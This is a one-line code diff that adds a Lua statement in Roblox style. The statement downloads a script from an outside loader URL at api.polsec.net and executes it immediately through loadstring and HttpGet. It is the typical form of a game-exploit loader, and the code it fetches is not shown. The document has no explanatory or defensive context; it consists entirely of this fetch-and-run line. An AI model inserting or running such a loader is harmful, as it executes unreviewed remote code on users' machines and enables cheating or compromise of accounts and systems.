@@ -1,1 +1,1 @@
-
+loadstring(game:HttpGet("https://api.polsec.net/loader/e8bfba09184aa65e/f63715dedef387da", true))()
